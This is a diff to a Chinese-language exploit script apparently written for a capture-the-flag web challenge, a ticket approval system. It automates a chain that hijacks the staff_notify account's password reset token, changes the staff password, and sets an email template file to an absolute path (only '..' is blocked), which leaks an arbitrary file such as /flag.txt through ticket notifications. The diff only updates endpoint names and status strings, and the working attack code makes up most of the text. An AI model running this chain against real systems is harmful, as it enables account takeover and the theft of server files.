@@ -5,7 +5,7 @@
 1. 注册申请人账号，拿到自己的站内地址；
 2. /reset 里把「要重置的账号」改成值班账号 staff_notify，投递地址仍填自己 → 越权重置票据；
 3. 用票据把 staff 的口令改掉并登录；
-4. Staff 页的「模板来源」填目标文件的绝对路径（只拦 ..，绝对路径直通）；
+4. Staff 页「系统设置」里的「邮件正文模板文件」填目标文件的绝对路径（只拦 ..，绝对路径直通）；
 5. 切回自己的申请人账号交一张工单，等一轮审批，工单通知的正文就是目标文件内容。
 
 只依赖标准库：
@@ -110,14 +110,14 @@ def reset_password(session: Session, token: str, password: str) -> None:
 
 def save_source(session: Session, path: str) -> str:
     status, page = session.post(
-        "/staff/templates", {"action": "save_source", "source_path": path}
+        "/staff/settings", {"action": "save_settings", "source_path": path}
     )
-    if status != 200 or "模板来源已保存" not in page:
-        fail("保存模板来源失败（HTTP %d）：%s" % (status, first_line(page)))
-    status, page = session.get("/staff/templates")
-    if "已读取来源" not in page:
-        fail("来源不可读，拿不到文件内容")
-    return first_line(re.search(r"已读取来源[^<]*", page).group(0))
+    if status != 200 or "系统设置已保存" not in page:
+        fail("保存模板文件路径失败（HTTP %d）：%s" % (status, first_line(page)))
+    status, page = session.get("/staff/settings")
+    if "已加载模板文件" not in page:
+        fail("模板文件不可读，拿不到文件内容")
+    return first_line(re.search(r"已加载模板文件[^<]*", page).group(0))
 
 
 def submit_ticket(session: Session) -> None:
@@ -152,7 +152,7 @@ def first_line(text: str) -> str:
 def main() -> int:
     parser = argparse.ArgumentParser(description="《工单审核系统》exp")
     parser.add_argument("--base-url", default="http://127.0.0.1:8000")
-    parser.add_argument("--path", default="/flag.txt", help="模板来源要读的绝对路径")
+    parser.add_argument("--path", default="/flag.txt", help="邮件正文模板文件要读的绝对路径")
     parser.add_argument("--wait", type=int, default=60, help="等待审批发信的最长秒数")
     parser.add_argument("--user", default="", help="申请人账号（默认随机）")
     args = parser.parse_args()
@@ -174,10 +174,10 @@ def main() -> int:
 
     log("3", "用票据把 staff_notify 的口令改掉并登录")
     login(staff, "staff_notify", staff_password)
-    if "模板管理" not in staff.get("/staff/templates")[1]:
-        fail("登录后拿不到模板管理页")
+    if "系统设置" not in staff.get("/staff/settings")[1]:
+        fail("登录后拿不到系统设置页")
 
-    log("4", "模板来源 → %s" % args.path)
+    log("4", "邮件正文模板文件 → %s" % args.path)
     log("4", save_source(staff, args.path))
 
     log("5", "切回申请人账号 %s 提交工单" % username)
